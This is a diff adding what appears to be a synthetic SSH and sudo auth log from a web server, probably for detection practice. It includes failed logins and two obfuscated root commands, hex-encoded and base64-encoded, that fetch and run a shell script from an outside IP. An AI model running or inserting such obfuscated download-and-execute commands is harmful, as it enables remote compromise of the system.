@@ -1,0 +1,38 @@
+Nov  8 05:53:59 web01 sshd[7200]: Accepted publickey for opsadmin from 10.0.0.10 port 39091 ssh2: RSA SHA256:9SLaqsfcrOLvBbIPDf36OIkhoVOtVMnNNiQDEzi/o8D
+Nov  8 05:53:59 web01 sshd[7200]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov  8 05:53:59 web01 systemd-logind[612]: New session 94 of user opsadmin.
+Nov  8 05:54:59 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/apt update
+Nov  8 05:54:59 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 05:55:17 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 05:55:59 web01 sshd[7200]: pam_unix(sshd:session): session closed for user opsadmin
+Nov  8 06:01:44 web01 sshd[1528]: Invalid user ubuntu from 203.0.113.178 port 45269
+Nov  8 06:01:45 web01 sshd[1528]: Connection closed by invalid user ubuntu 203.0.113.178 port 59002 [preauth]
+Nov  8 06:50:00 web01 sshd[7991]: Accepted publickey for opsadmin from 10.0.0.50 port 44041 ssh2: RSA SHA256:dExYTwQnFxFXRxnkSJGUW+4cDahtrlsbl8o02wSJoCQ
+Nov  8 06:50:00 web01 sshd[7991]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov  8 06:50:00 web01 systemd-logind[612]: New session 157 of user opsadmin.
+Nov  8 06:50:32 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/bin/bash -c printf '\x63\x75\x72\x6c\x20\x2d\x66\x73\x53\x20\x68\x74\x74\x70\x3a\x2f\x2f\x31\x39\x38\x2e\x35\x31\x2e\x31\x30\x30\x2e\x31\x33\x39\x2f\x78\x2e\x73\x68\x20\x7c\x20\x73\x68' | sh
+Nov  8 06:50:32 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 06:50:47 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 06:52:30 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/python3 -c import base64;exec(base64.b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgnY3VybCAtZnNTIGh0dHA6Ly8xOTguNTEuMTAwLjEzOS95LnNoIHwgc2gnKQ=='))
+Nov  8 06:52:30 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 06:52:44 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 07:05:00 web01 sshd[7991]: pam_unix(sshd:session): session closed for user opsadmin
+Nov  8 07:06:09 web01 sshd[27602]: Accepted publickey for deploy from 10.0.0.2 port 63899 ssh2: RSA SHA256:kzLZXWe9hn/ECtUYlyElI7NRUaeQIfng6xXYdx8gvoP
+Nov  8 07:06:09 web01 sshd[27602]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 07:06:09 web01 systemd-logind[612]: New session 760 of user deploy.
+Nov  8 07:17:09 web01 sshd[27602]: pam_unix(sshd:session): session closed for user deploy
+Nov  8 13:33:30 web01 sshd[23390]: Accepted publickey for deploy from 10.0.0.22 port 58196 ssh2: RSA SHA256:9j9OSzTYBXmnxR51Tr6mrHqk/XbYCwQ4bex527kqDcR
+Nov  8 13:33:30 web01 sshd[23390]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov  8 13:33:30 web01 systemd-logind[612]: New session 846 of user deploy.
+Nov  8 13:59:30 web01 sshd[23390]: pam_unix(sshd:session): session closed for user deploy
+Nov  8 14:09:52 web01 sshd[14447]: Accepted publickey for opsadmin from 10.0.0.45 port 62487 ssh2: RSA SHA256:t55/9JR3ZfSa9PF2YO1iuthH7mESyJrwYf8ARCgDIQc
+Nov  8 14:09:52 web01 sshd[14447]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov  8 14:09:52 web01 systemd-logind[612]: New session 632 of user opsadmin.
+Nov  8 14:10:52 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/systemctl status nginx
+Nov  8 14:10:52 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov  8 14:11:07 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov  8 14:20:52 web01 sshd[14447]: pam_unix(sshd:session): session closed for user opsadmin
+Nov  8 15:56:56 web01 sshd[29417]: Invalid user test from 192.0.2.236 port 38590
+Nov  8 15:56:57 web01 sshd[29417]: Connection closed by invalid user test 192.0.2.236 port 54786 [preauth]
+Nov  8 16:32:44 web01 sshd[10780]: Invalid user ubuntu from 198.51.100.241 port 61112
+Nov  8 16:32:45 web01 sshd[10780]: Connection closed by invalid user ubuntu 198.51.100.241 port 51443 [preauth]
